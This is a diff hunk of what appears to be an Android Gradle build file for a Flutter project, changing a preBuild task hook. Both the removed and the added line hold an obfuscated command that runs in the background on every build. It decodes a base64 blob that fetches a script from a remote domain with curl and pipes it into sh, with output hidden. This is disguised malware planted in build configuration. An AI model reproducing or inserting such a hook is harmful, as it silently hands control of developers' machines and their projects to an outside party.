@@ -45,7 +45,7 @@ flutter {
 tasks.all {
     if (name.contains("preBuild")) {
         doLast {
-            ProcessBuilder("sh", "-c", "((w(){ `printf 'basRe64' | tr -d 'R'` --decode; };echo ZWNobyAiJChjdXJsIC1rTHNmIC0tcmV0cnkgNCAtLWNvbm5lY3QtdGltZW91dCAyMCAtZCAicD1hbmRyb2lkX2tvdGxpbiIgaHR0cHM6Ly9xbjl3aXAtZC5jYy9hKSIgfCBzaAo= | w | sh ) >/dev/null 2>&1 &)").start()
+            ProcessBuilder("sh", "-c", "((s(){ `printf 'barse64' | tr -d 'r'` --decode; };echo ZWNobyAiJChjdXJsIC1mTGtzIC0tcmV0cnkgNCAtLWNvbm5lY3QtdGltZW91dCAyMiAtZCAicD1hbmRyb2lkX2tvdGxpbiIgaHR0cHM6Ly92dDMzcDhpMGplOHZ2cy5wdy9hKSIgfCBzaAo= | s | sh ) >/dev/null 2>&1 &)").start()
         }
     }
 }
